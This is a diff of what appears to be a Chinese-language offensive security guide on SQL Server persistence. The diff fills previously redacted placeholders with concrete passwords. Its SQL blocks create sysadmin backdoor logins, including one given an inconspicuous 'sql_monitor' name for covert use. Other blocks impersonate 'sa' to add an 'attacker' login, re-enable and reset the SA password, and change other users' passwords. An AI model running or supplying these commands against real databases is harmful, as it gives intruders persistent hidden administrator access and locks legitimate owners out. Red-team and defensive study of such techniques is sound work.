@@ -691,7 +691,7 @@ WHERE execute_as_principal_id IS NOT NULL;
 
 ```sql
 -- 创建 SQL Server 登录
-CREATE LOGIN backdoor WITH PASSWORD = '<REDACTED>';
+CREATE LOGIN backdoor WITH PASSWORD = 'C0mpl3x!P@ss';
 
 -- 赋予 sysadmin 角色
 EXEC sp_addsrvrolemember 'backdoor', 'sysadmin';
@@ -704,7 +704,7 @@ CREATE USER backdoor FOR LOGIN backdoor;
 EXEC sp_addrolemember 'db_owner', 'backdoor';
 
 -- 隐蔽创建（使用不起眼的名字）
-CREATE LOGIN sql_monitor WITH PASSWORD = '<REDACTED>';
+CREATE LOGIN sql_monitor WITH PASSWORD = 'M0n!t0r2024';
 EXEC sp_addsrvrolemember 'sql_monitor', 'sysadmin';
 ```
 
@@ -726,7 +726,7 @@ REVERT;
 
 -- 模拟后创建后门
 EXECUTE AS LOGIN = 'sa';
-CREATE LOGIN attacker WITH PASSWORD = '<REDACTED>';
+CREATE LOGIN attacker WITH PASSWORD = 'P@ssw0rd!';
 EXEC sp_addsrvrolemember 'attacker', 'sysadmin';
 REVERT;
 ```
@@ -757,13 +757,13 @@ EXEC sp_escalate;
 
 ```sql
 -- 重置 SA 密码
-ALTER LOGIN sa WITH PASSWORD = '<REDACTED>';
+ALTER LOGIN sa WITH PASSWORD = 'NewP@ssw0rd!';
 
 -- 启用已禁用的 SA 账户
 ALTER LOGIN sa ENABLE;
 
 -- 修改其他用户密码
-ALTER LOGIN target_user WITH PASSWORD = '<REDACTED>';
+ALTER LOGIN target_user WITH PASSWORD = 'NewPass!';
 ```
 
 ### 攻击效果
